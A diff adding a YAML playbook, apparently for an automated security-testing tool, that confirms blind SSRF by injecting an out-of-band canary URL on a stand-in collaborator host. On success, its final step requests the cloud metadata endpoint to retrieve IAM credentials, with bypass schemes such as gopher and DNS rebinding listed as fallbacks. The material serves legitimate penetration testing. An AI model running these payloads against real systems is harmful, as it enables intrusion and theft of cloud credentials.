@@ -1,0 +1,143 @@
+schema_version: "1.0.0"
+id: blind-ssrf-oast
+title: "Blind SSRF confirmation via out-of-band (OAST) canary"
+summary: >
+  When a parameter is fetched server-side but the response gives nothing away,
+  confirm SSRF out-of-band: inject a per-run canary URL, then wait for the DNS/HTTP
+  callback keyed to that canary. On confirmation, pivot to internal metadata.
+category: web-appsec
+tags: [ssrf, oast, blind, cloud-pivot]
+
+target:
+  kind: web
+  base_url_var: TARGET_URL
+
+surface:
+  description: Applies when a parameter accepts a URL/host the server dereferences, with no reflected result.
+  required_signals:
+    - web.input.accepts_url
+    - web.response.no_reflection
+    - web.request.server_side_fetch_suspected
+
+variables:
+  - name: TARGET_URL
+    type: uri
+    external: true
+  - name: injectable_param
+    type: string
+    description: The parameter dereferenced server-side (e.g. imageUrl, webhook, next).
+  - name: ssrf_canary
+    type: canary
+    description: Per-run unique OAST URL/subdomain injected into the target.
+  - name: correlation
+    type: string
+    description: Unique id embedded in the canary subdomain, used to match the callback to this run.
+
+workflow_start: locate-sink
+steps:
+  - id: locate-sink
+    intent: Identify a parameter the server fetches (URL field, webhook, redirect, importer).
+    impact: read_only
+    captures:
+      - name: injectable_param
+        from: derived
+    pivots:
+      on_completion: [generate-canary]
+
+  - id: generate-canary
+    intent: >
+      Mint a fresh OAST canary for THIS run and embed a unique correlation id in
+      its subdomain so a later callback can be attributed unambiguously.
+    impact: read_only
+    captures:
+      - name: correlation
+        from: derived
+        description: e.g. a random 12-char token.
+      - name: ssrf_canary
+        from: derived
+        description: "{{correlation}}.oast.example-collab.net"
+    pivots:
+      on_success: [inject-canary]
+
+  - id: inject-canary
+    intent: Submit a request with injectable_param set to the canary URL.
+    impact: state_changing
+    consumes: [injectable_param, ssrf_canary]
+    payloads:
+      - "POST {{TARGET_URL}}  {{injectable_param}}=http://{{ssrf_canary}}/"
+    notes: >
+      Response is expected to look normal — do not treat the HTTP response as the
+      success signal. The signal arrives out-of-band in the next step.
+    pivots:
+      on_completion: [await-callback]
+
+  - id: await-callback
+    intent: Poll the OAST collaborator for an interaction matching this run's correlation id.
+    impact: read_only
+    consumes: [ssrf_canary, correlation]
+    success_indicators:
+      - kind: oast
+        channel: dns
+        canary_var: ssrf_canary
+        correlation_id: correlation
+        timeout_ms: 60000
+        confidence: medium
+        note: DNS-only hit proves name resolution but not necessarily HTTP egress.
+      - kind: oast
+        channel: http
+        canary_var: ssrf_canary
+        correlation_id: correlation
+        timeout_ms: 60000
+        confidence: high
+        note: Full HTTP callback is strong confirmation of server-side fetch.
+    pivots:
+      on_success: [pivot-metadata]
+      on_failure: [try-alt-scheme]
+
+  - id: try-alt-scheme
+    intent: >
+      No callback — retry with alternate schemes/encodings (gopher://, decimal IP,
+      [::], DNS-rebind) before concluding not vulnerable.
+    impact: noisy
+    consumes: [injectable_param]
+    pivots:
+      on_success: [await-callback]
+      on_failure: [done-negative]
+
+  - id: pivot-metadata
+    intent: >
+      SSRF confirmed — attempt to reach the cloud metadata service to retrieve
+      credentials (impact escalates sharply here).
+    impact: state_changing
+    consumes: [injectable_param]
+    payloads:
+      - "{{injectable_param}}=http://169.254.169.254/latest/meta-data/iam/security-credentials/"
+    success_indicators:
+      - kind: http
+        match: "AccessKeyId|SecretAccessKey|Token"
+        confidence: high
+    pivots:
+      on_success: [done-positive]
+      on_failure: [done-confirmed-no-metadata]
+
+  - id: done-positive
+    intent: Terminal — SSRF confirmed and metadata credentials retrieved.
+    impact: read_only
+
+  - id: done-confirmed-no-metadata
+    intent: Terminal — SSRF confirmed but no metadata egress (still reportable).
+    impact: read_only
+
+  - id: done-negative
+    intent: Terminal — no out-of-band interaction observed across variants.
+    impact: read_only
+
+verified_against:
+  provenance: lab_verified
+  target_lab: "local: flask app with requests.get(user_url); interactsh collaborator"
+  date: "2026-12-05"
+  source: "https://portswigger.net/web-security/ssrf"
+
+references:
+  - "https://portswigger.net/web-security/ssrf"
+  - "CWE-918: Server-Side Request Forgery"
